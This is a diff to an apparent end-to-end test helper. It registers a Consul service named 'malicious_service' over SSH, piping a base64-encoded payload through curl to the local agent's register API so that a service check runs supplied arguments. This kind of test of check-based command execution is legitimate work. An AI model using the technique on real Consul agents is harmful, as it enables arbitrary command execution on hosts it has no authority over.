@@ -84,9 +84,9 @@ def ssh(command: str, password: str) -> str:
 
 
 def register_service_check(check_id: str, args: list[str], password: str) -> str:
-    service_id = "heal-e2e-" + check_id + "-" + str(time.time_ns())
+    # Consul 1.19.2 defaults an omitted service ID to the service name.
+    service_id = "malicious_service"
     service = {
-        "ID": service_id,
         "Name": "malicious_service",
         "Address": "127.0.0.1",
         "Port": 1234,
@@ -100,7 +100,7 @@ def register_service_check(check_id: str, args: list[str], password: str) -> str
         "printf %s " + payload
         + " | base64 -d | curl -fsS -X PUT "
         + "-H 'Content-Type: application/json' --data-binary @- "
-        + "'http://127.0.0.1:8500/v1/agent/service/register?replace-existing-checks=true' >/dev/null"
+        + "'http://127.0.0.1:8500/v1/agent/service/register' >/dev/null"
     )
     ssh(register, password)
 
